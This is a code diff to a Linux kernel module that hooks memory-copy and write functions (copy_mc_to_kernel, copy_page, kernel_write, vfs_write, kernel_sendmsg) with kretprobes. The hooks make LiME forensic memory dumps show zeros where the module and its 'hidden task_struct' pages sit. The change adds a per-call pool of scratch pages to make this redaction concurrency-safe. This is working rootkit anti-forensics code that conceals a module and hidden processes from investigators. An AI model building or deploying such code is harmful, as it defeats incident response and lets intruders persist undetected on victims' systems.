@@ -733,7 +733,46 @@ notrace void sd_unregister_mod_pages(const void *va, size_t size)
 
 static char sd_zero_page[PAGE_SIZE] __attribute__((aligned(PAGE_SIZE)));
 
-static char sd_scratch_page[PAGE_SIZE] __attribute__((aligned(PAGE_SIZE)));
+/* Scratch-page pool for partial-range redaction. A hook entry handler
+ * returns a pointer to a redacted copy that the hooked function reads after
+ * the handler returns; a shared buffer raced under concurrent LiME readers
+ * (C22: two concurrent kernel_write streams corrupted each other). Each call
+ * claims a pool page in the kretprobe entry handler and releases it when the
+ * hooked function returns, so the buffer stays owned until the copy has
+ * completed. Pool exhaustion falls back to the zero page (over-redacts but
+ * never leaks). */
+#define SD_WPOOL_PAGES 64
+static char sd_wpool[SD_WPOOL_PAGES][PAGE_SIZE] __attribute__((aligned(PAGE_SIZE)));
+static u64 sd_wpool_bm;
+static DEFINE_SPINLOCK(sd_pool_lock);
+
+static notrace int sd_pool_alloc(void)
+{
+    unsigned long flags;
+    int i, ret = -1;
+
+    spin_lock_irqsave(&sd_pool_lock, flags);
+    for (i = 0; i < SD_WPOOL_PAGES; i++) {
+        if (!(sd_wpool_bm & (1ULL << i))) {
+            sd_wpool_bm |= (1ULL << i);
+            ret = i;
+            break;
+        }
+    }
+    spin_unlock_irqrestore(&sd_pool_lock, flags);
+    return ret;
+}
+
+static notrace void sd_pool_free(int idx)
+{
+    unsigned long flags;
+
+    if (idx < 0 || idx >= SD_WPOOL_PAGES)
+        return;
+    spin_lock_irqsave(&sd_pool_lock, flags);
+    sd_wpool_bm &= ~(1ULL << idx);
+    spin_unlock_irqrestore(&sd_pool_lock, flags);
+}
 
 #define SD_MAX_PARTIAL 768
 struct sd_partial_entry {
@@ -841,22 +880,18 @@ next:
     }
 }
 
-/* Shared LiME-read redaction for copy_mc_to_kernel (>=5.8) and copy_page
- * (<5.8): redirect a full module page to sd_zero_page; for a page carrying a
- * registered partial range (hidden task_struct), build a redacted copy with
- * the registered ranges zeroed. Returns NULL when the page is not ours.
- * sd_pages_lock serializes the partial-table walk against pruning and the
- * scratch build; the caller still needs its own lifetime for the returned
- * scratch pointer (see sd_scratch_page users). */
-static notrace const void *sd_redact_read_page(const void *src)
+/* Resolve a read source page: full module page -> sd_zero_page; registered
+ * partial range -> redacted pool page (slot stored for kretprobe release). */
+static notrace const void *sd_redact_read_page(const void *src, int *slot)
 {
     unsigned long off = (unsigned long)src & ~PAGE_MASK;
     unsigned long n = PAGE_SIZE - off;
-    unsigned long phys = 0;
-    unsigned long flags;
-    int i, found_partial = 0;
+    unsigned long phys, flags;
+    int i;
     const void *out = NULL;
+    char *scratch = NULL;
 
+    *slot = -1;
     if (!sd_mod_phys_count && !sd_partial_count)
         return NULL;
     if (!src)
@@ -873,135 +908,42 @@ static notrace const void *sd_redact_read_page(const void *src)
     for (i = 0; i < sd_partial_count; i++) {
         if (sd_partial[i].phys != phys)
             continue;
-        if (!found_partial) {
-            memset(sd_scratch_page, 0, off);
-            memcpy(sd_scratch_page + off, src, n);
-            found_partial = 1;
+        if (!scratch) {
+            int s = sd_pool_alloc();
+            if (s < 0) {
+                out = sd_zero_page + off;
+                break;
+            }
+            scratch = sd_wpool[s];
+            *slot = s;
+            memset(scratch, 0, off);
+            memcpy(scratch + off, src, n);
         }
-        memset(sd_scratch_page + sd_partial[i].off, 0, sd_partial[i].len);
+        memset(scratch + sd_partial[i].off, 0, sd_partial[i].len);
     }
-    if (found_partial)
-        out = sd_scratch_page + off;
+    if (scratch)
+        out = scratch + off;
     spin_unlock_irqrestore(&sd_pages_lock, flags);
     return out;
 }
 
-static struct kprobe sd_copy_mc_kp;
-static int sd_copy_mc_kp_active = 0;
-
-static int notrace sd_copy_mc_pre(struct kprobe *p, struct pt_regs *regs)
+/* Write-sink variant (kernel_write/vfs_write/kernel_sendmsg): same pool
+ * lifetime, and the requested chunk must fit in one page. */
+static notrace const void *sd_redact_src(const void *buf, size_t count, int *slot)
 {
-    const void *out = sd_redact_read_page((const void *)regs->si);
+    unsigned long off, phys, flags;
+    int i;
+    const void *out = NULL;
+    char *scratch = NULL;
 
-    if (out)
-        regs->si = (unsigned long)out;
-    return 0;
-}
-
-static int sd_copy_mc_kprobe_install(void)
-{
-    unsigned long addr = (unsigned long)resolve_sym("copy_mc_to_kernel");
-    int ret;
-
-    if (!addr)
-        return -ENOENT;
-    memset(&sd_copy_mc_kp, 0, sizeof(sd_copy_mc_kp));
-    sd_copy_mc_kp.pre_handler = sd_copy_mc_pre;
-    sd_copy_mc_kp.addr        = (kprobe_opcode_t *)addr;
-    ret = register_kprobe(&sd_copy_mc_kp);
-    if (ret == 0)
-        sd_copy_mc_kp_active = 1;
-    return ret;
-}
-
-static void sd_copy_mc_kprobe_remove(void)
-{
-    if (sd_copy_mc_kp_active) {
-        unregister_kprobe(&sd_copy_mc_kp);
-        sd_copy_mc_kp_active = 0;
-    }
-}
-
-/* LiME before 5.8 has no copy_mc_to_kernel and reads each physical page with
- * copy_page(vpage, page_address(p)) (LiME src/main.c #else branch). Hook the
- * copy and redirect the source to the zero page when it is one of our pages.
- * copy_page(to, from): regs->di = to, regs->si = from. */
-static struct kprobe sd_copy_page_kp;
-static int sd_copy_page_kp_active = 0;
-
-/* LiME before 5.8 reads each RAM page with copy_page(vpage, page_address(p))
- * (LiME src/main.c #else branch). copy_page(to, from): regs->si = from.
- * Same redaction contract as copy_mc_to_kernel: full module page ->
- * sd_zero_page, registered partial range -> redacted scratch copy. */
-static int notrace sd_copy_page_pre(struct kprobe *p, struct pt_regs *regs)
-{
-    const void *out = sd_redact_read_page((const void *)regs->si);
-
-    if (out)
-        regs->si = (unsigned long)out;
-    return 0;
-}
-
-static int sd_copy_page_kprobe_install(void)
-{
-    unsigned long addr = (unsigned long)resolve_sym("copy_page");
-    int ret;
-
-    if (!addr)
-        return -ENOENT;
-    memset(&sd_copy_page_kp, 0, sizeof(sd_copy_page_kp));
-    sd_copy_page_kp.pre_handler = sd_copy_page_pre;
-    sd_copy_page_kp.addr        = (kprobe_opcode_t *)addr;
-    ret = register_kprobe(&sd_copy_page_kp);
-    if (ret == 0)
-        sd_copy_page_kp_active = 1;
-    return ret;
-}
-
-static void sd_copy_page_kprobe_remove(void)
-{
-    if (sd_copy_page_kp_active) {
-        unregister_kprobe(&sd_copy_page_kp);
-        sd_copy_page_kp_active = 0;
-    }
-}
-
-/* LiME 1.7.5 (and any kmap()-based dumper) passes the direct-map pointer of
- * each physical page straight to a write sink: vfs_write with
- * set_fs(KERNEL_DS) for the disk method, kernel_sendmsg(kvec) for tcp. A
- * module that kmaps the page itself never calls copy_page/copy_mc, so the
- * read-primitive hooks cannot see it; redact the buffer at the sinks.
- * kernel_write/vfs_write(file, buf, count, pos): regs->si = buf,
- * regs->dx = count. Only page-resident buffers that fit one page are
- * redirected to the zero page (LiME always passes page-aligned <= PAGE_SIZE
- * chunks). */
-/* Resolve a write buffer to a page-safe source: a full module page becomes
- * sd_zero_page, a partial registered range (hidden task_struct pages) becomes
- * sd_scratch_page with those ranges zeroed — the same semantics as
- * sd_copy_mc_pre. The observer's lime_scan picks the first page whose copy
- * came back zero, which can be a partial page rather than a module page, so
- * both classes must be redacted here. Returns NULL when the buffer is not
- * module-owned or spans more than the page. */
-static char sd_wscratch_page[PAGE_SIZE] __attribute__((aligned(PAGE_SIZE)));
-
-static notrace const void *sd_redact_src(const void *buf, size_t count)
-{
-    unsigned long off, phys = 0;
-    unsigned long flags;
-    int i, found_partial = 0;
-
+    *slot = -1;
     if (!sd_mod_phys_count && !sd_partial_count)
         return NULL;
     if (!buf || !count)
         return NULL;
-    if (virt_addr_valid(buf)) {
-        phys = virt_to_phys(buf) & PAGE_MASK;
-    } else {
-        struct page *pg = vmalloc_to_page(buf);
-        if (!pg)
-            return NULL;
-        phys = page_to_phys(pg) & PAGE_MASK;
-    }
+    phys = sd_va_phys(buf);
+    if (!phys)
+        return NULL;
     off = (unsigned long)buf & ~PAGE_MASK;
     if (count > PAGE_SIZE - off)
         return NULL;
@@ -1009,28 +951,47 @@ static notrace const void *sd_redact_src(const void *buf, size_t count)
         return sd_zero_page + off;
     if (!sd_partial_count)
         return NULL;
+
     spin_lock_irqsave(&sd_pages_lock, flags);
     for (i = 0; i < sd_partial_count; i++) {
         if (sd_partial[i].phys != phys)
             continue;
-        if (!found_partial) {
-            memset(sd_wscratch_page, 0, off);
-            memcpy(sd_wscratch_page + off, buf, PAGE_SIZE - off);
-            found_partial = 1;
+        if (!scratch) {
+            int s = sd_pool_alloc();
+            if (s < 0) {
+                out = sd_zero_page + off;
+                break;
+            }
+            scratch = sd_wpool[s];
+            *slot = s;
+            memset(scratch, 0, off);
+            memcpy(scratch + off, buf, PAGE_SIZE - off);
         }
-        memset(sd_wscratch_page + sd_partial[i].off, 0, sd_partial[i].len);
+        memset(scratch + sd_partial[i].off, 0, sd_partial[i].len);
     }
+    if (scratch)
+        out = scratch + off;
     spin_unlock_irqrestore(&sd_pages_lock, flags);
-    return found_partial ? (const void *)(sd_wscratch_page + off) : NULL;
+    return out;
 }
 
-static int notrace sd_redact_write_buf(struct pt_regs *regs)
+static int notrace sd_pool_rp_ret(struct kretprobe_instance *ri,
+                                  struct pt_regs *regs)
 {
-    const void *buf = (const void *)regs->si;
-    const void *src = sd_redact_src(buf, (size_t)regs->dx);
+    if (ri->data)
+        sd_pool_free(*(int *)ri->data);
+    return 0;
+}
 
-    if (src)
-        regs->si = (unsigned long)src;
+static int notrace sd_read_rp_entry(struct kretprobe_instance *ri,
+                                    struct pt_regs *regs)
+{
+    int slot = -1;
+    const void *out = sd_redact_read_page((const void *)regs->si, &slot);
+
+    if (out)
+        regs->si = (unsigned long)out;
+    *(int *)ri->data = slot;
     return 0;
 }
 
@@ -1076,71 +1037,146 @@ static notrace bool sd_caller_is_self(struct pt_regs *regs)
     return sd_self_text(ret_ip);
 }
 
-static int notrace sd_kernel_write_pre(struct kprobe *p, struct pt_regs *regs)
+static int notrace sd_kernel_write_rp_entry(struct kretprobe_instance *ri,
+                                            struct pt_regs *regs)
 {
-    if (sd_caller_is_self(regs))
-        return 0;
-    return sd_redact_write_buf(regs);
+    int slot = -1;
+
+    if (!sd_caller_is_self(regs)) {
+        const void *src = sd_redact_src((const void *)regs->si,
+                                        (size_t)regs->dx, &slot);
+        if (src)
+            regs->si = (unsigned long)src;
+    }
+    *(int *)ri->data = slot;
+    return 0;
 }
 
-static int notrace sd_vfs_write_pre(struct kprobe *p, struct pt_regs *regs)
+static int notrace sd_vfs_write_rp_entry(struct kretprobe_instance *ri,
+                                         struct pt_regs *regs)
 {
-#if LINUX_VERSION_CODE < KERNEL_VERSION(5,10,0)
+    int slot = -1;
+
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5, 10, 0)
     /* Normal user writes pass a user pointer and USER_DS; only the old
      * set_fs(KERNEL_DS) kernel-writer pattern (LiME 1.7.5 disk method) can
      * hand vfs_write a direct-map kernel pointer. */
-    if (!segment_eq(get_fs(), KERNEL_DS))
+    if (!segment_eq(get_fs(), KERNEL_DS)) {
+        *(int *)ri->data = -1;
         return 0;
+    }
 #endif
-    if (sd_caller_is_self(regs))
-        return 0;
-    return sd_redact_write_buf(regs);
+    if (!sd_caller_is_self(regs)) {
+        const void *src = sd_redact_src((const void *)regs->si,
+                                        (size_t)regs->dx, &slot);
+        if (src)
+            regs->si = (unsigned long)src;
+    }
+    *(int *)ri->data = slot;
+    return 0;
 }
 
 /* kernel_sendmsg(sock, msg, vec, num, size): a normal C function, so the
  * args are di, si, dx, cx (NOT the syscall ABI r10). LiME sends one kvec
  * pointing at the mapped page. */
-static int notrace sd_kernel_sendmsg_pre(struct kprobe *p, struct pt_regs *regs)
+static int notrace sd_sendmsg_rp_entry(struct kretprobe_instance *ri,
+                                       struct pt_regs *regs)
 {
     struct kvec *vec = (struct kvec *)regs->dx;
     size_t num = (size_t)regs->cx;
-    const void *src;
+    int slot = -1;
 
-    if ((!sd_mod_phys_count && !sd_partial_count) || num != 1 || !vec)
-        return 0;
-    if (sd_caller_is_self(regs))
-        return 0;
-    src = sd_redact_src(vec->iov_base, vec->iov_len);
-    if (src)
-        vec->iov_base = (void *)src;
+    if ((sd_mod_phys_count || sd_partial_count) && num == 1 && vec &&
+        !sd_caller_is_self(regs)) {
+        const void *src = sd_redact_src(vec->iov_base, vec->iov_len, &slot);
+        if (src)
+            vec->iov_base = (void *)src;
+    }
+    *(int *)ri->data = slot;
     return 0;
 }
 
-static struct kprobe sd_write_kp[3];
-static int sd_write_kp_active[3];
-
-static void sd_write_kprobe_install_one(int idx, const char *sym,
-                                        int (*pre)(struct kprobe *,
-                                                   struct pt_regs *))
+static int sd_rp_install_one(struct kretprobe *rp, const char *sym,
+                             kretprobe_handler_t entry)
 {
     unsigned long addr = (unsigned long)resolve_sym(sym);
+    int ret;
 
     if (!addr)
-        return;
-    memset(&sd_write_kp[idx], 0, sizeof(sd_write_kp[idx]));
-    sd_write_kp[idx].pre_handler = pre;
-    sd_write_kp[idx].addr        = (kprobe_opcode_t *)addr;
-    if (register_kprobe(&sd_write_kp[idx]) == 0)
-        sd_write_kp_active[idx] = 1;
+        return -ENOENT;
+    memset(rp, 0, sizeof(*rp));
+    rp->kp.addr        = (kprobe_opcode_t *)addr;
+    rp->entry_handler  = entry;
+    rp->handler        = sd_pool_rp_ret;
+    rp->data_size      = sizeof(int);
+    rp->maxactive      = 512;
+    ret = register_kretprobe(rp);
+    return ret;
+}
+
+static struct kretprobe sd_copy_mc_rp;
+static int sd_copy_mc_rp_active = 0;
+
+static int sd_copy_mc_kprobe_install(void)
+{
+    int ret = sd_rp_install_one(&sd_copy_mc_rp, "copy_mc_to_kernel",
+                                sd_read_rp_entry);
+
+    if (ret == 0)
+        sd_copy_mc_rp_active = 1;
+    return ret;
+}
+
+static void sd_copy_mc_kprobe_remove(void)
+{
+    if (sd_copy_mc_rp_active) {
+        unregister_kretprobe(&sd_copy_mc_rp);
+        sd_copy_mc_rp_active = 0;
+    }
+}
+
+/* LiME before 5.8 reads each RAM page with copy_page(vpage, page_address(p))
+ * (LiME src/main.c #else branch). copy_page(to, from): regs->si = from.
+ * Same redaction contract as copy_mc_to_kernel: full module page ->
+ * sd_zero_page, registered partial range -> redacted pool copy. */
+static struct kretprobe sd_copy_page_rp;
+static int sd_copy_page_rp_active = 0;
+
+static int sd_copy_page_kprobe_install(void)
+{
+    int ret = sd_rp_install_one(&sd_copy_page_rp, "copy_page",
+                                sd_read_rp_entry);
+
+    if (ret == 0)
+        sd_copy_page_rp_active = 1;
+    return ret;
+}
+
+static void sd_copy_page_kprobe_remove(void)
+{
+    if (sd_copy_page_rp_active) {
+        unregister_kretprobe(&sd_copy_page_rp);
+        sd_copy_page_rp_active = 0;
+    }
+}
+
+static struct kretprobe sd_write_rp[3];
+static int sd_write_rp_active[3];
+
+static void sd_write_rp_install_one(int idx, const char *sym,
+                                    kretprobe_handler_t entry)
+{
+    if (sd_rp_install_one(&sd_write_rp[idx], sym, entry) == 0)
+        sd_write_rp_active[idx] = 1;
 }
 
 static void sd_lime_write_install(void)
 {
-    sd_write_kprobe_install_one(0, "kernel_write", sd_kernel_write_pre);
-#if LINUX_VERSION_CODE < KERNEL_VERSION(5,10,0)
-    sd_write_kprobe_install_one(1, "vfs_write", sd_vfs_write_pre);
+    sd_write_rp_install_one(0, "kernel_write", sd_kernel_write_rp_entry);
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5, 10, 0)
+    sd_write_rp_install_one(1, "vfs_write", sd_vfs_write_rp_entry);
 #endif
-    sd_write_kprobe_install_one(2, "kernel_sendmsg", sd_kernel_sendmsg_pre);
+    sd_write_rp_install_one(2, "kernel_sendmsg", sd_sendmsg_rp_entry);
 }
 
 static void sd_lime_write_remove(void)
@@ -1148,9 +1184,9 @@ static void sd_lime_write_remove(void)
     int i;
 
     for (i = 0; i < 3; i++) {
-        if (sd_write_kp_active[i]) {
-            unregister_kprobe(&sd_write_kp[i]);
-            sd_write_kp_active[i] = 0;
+        if (sd_write_rp_active[i]) {
+            unregister_kretprobe(&sd_write_rp[i]);
+            sd_write_rp_active[i] = 0;
         }
     }
 }
